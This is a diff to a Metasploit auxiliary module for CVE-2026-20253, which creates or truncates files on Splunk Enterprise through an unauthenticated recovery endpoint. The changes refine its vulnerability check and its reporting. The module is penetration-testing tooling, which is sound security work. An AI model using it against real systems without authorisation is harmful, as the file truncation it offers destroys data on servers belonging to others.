@@ -58,6 +58,11 @@ class MetasploitModule < Msf::Auxiliary
         OptEnum.new('ACTION', [true, 'Operation to attempt on FILEPATH (the endpoint creates missing files and truncates existing ones)', 'CREATE', ['CREATE', 'TRUNCATE']])
       ]
     )
+
+    # The recovery endpoints need no credentials; leaving these registered would
+    # let the HTTP client retry a 401 challenge with user-supplied credentials and
+    # turn an authenticated response into a misleading check result.
+    deregister_options('HttpUsername', 'HttpPassword')
   end
 
   def backup_uri
@@ -65,6 +70,14 @@ class MetasploitModule < Msf::Auxiliary
   end
 
   def check
+    # Identify the product first: a generic HTTP 400 or catch-all 200 from an
+    # unrelated server must not be reported as a vulnerable Splunk instance.
+    res = send_request_cgi('method' => 'GET', 'uri' => normalize_uri(target_uri.path, 'en-US', 'account', 'login'))
+    return Exploit::CheckCode::Unknown('Connection failed') unless res
+
+    splunk = res.body.to_s.include?('Splunk') || res.headers.to_s.include?('Splunk')
+    return Exploit::CheckCode::Unknown('The target does not appear to be Splunk Enterprise') unless splunk && res.code == 200
+
     # A malformed request distinguishes a reachable, unauthenticated endpoint
     # (HTTP 400) from a patched one that requires authentication (401/403).
     # The fixed-version behavior has not been verified against a patched build.
@@ -80,9 +93,13 @@ class MetasploitModule < Msf::Auxiliary
 
     case res.code
     when 400
-      Exploit::CheckCode::Appears('The PostgreSQL sidecar recovery endpoint is reachable without authentication (HTTP 400)')
+      Exploit::CheckCode::Appears('Splunk detected and the PostgreSQL sidecar recovery endpoint is reachable without authentication (HTTP 400)')
     when 200
-      Exploit::CheckCode::Appears('The PostgreSQL sidecar recovery endpoint accepted an unauthenticated request (HTTP 200)')
+      if res.body.to_s.match?(/backupFile|database|state/i)
+        Exploit::CheckCode::Appears('Splunk detected and the PostgreSQL sidecar recovery endpoint accepted an unauthenticated request (HTTP 200)')
+      else
+        Exploit::CheckCode::Unknown('HTTP 200 without a recognizable sidecar response body')
+      end
     when 401, 403
       Exploit::CheckCode::Safe("The recovery endpoint requires authentication (HTTP #{res.code})")
     when 301, 302, 303
@@ -149,7 +166,7 @@ class MetasploitModule < Msf::Auxiliary
         port: rport,
         proto: 'tcp',
         name: name,
-        info: "CVE-2026-20253: #{action.downcase} of #{path} via the PostgreSQL sidecar recovery endpoint",
+        info: "CVE-2026-20253: requested #{action.downcase} of #{path} via the PostgreSQL sidecar recovery endpoint (queued, not read back)",
         refs: ['CVE-2026-20253']
       )
       report_note(
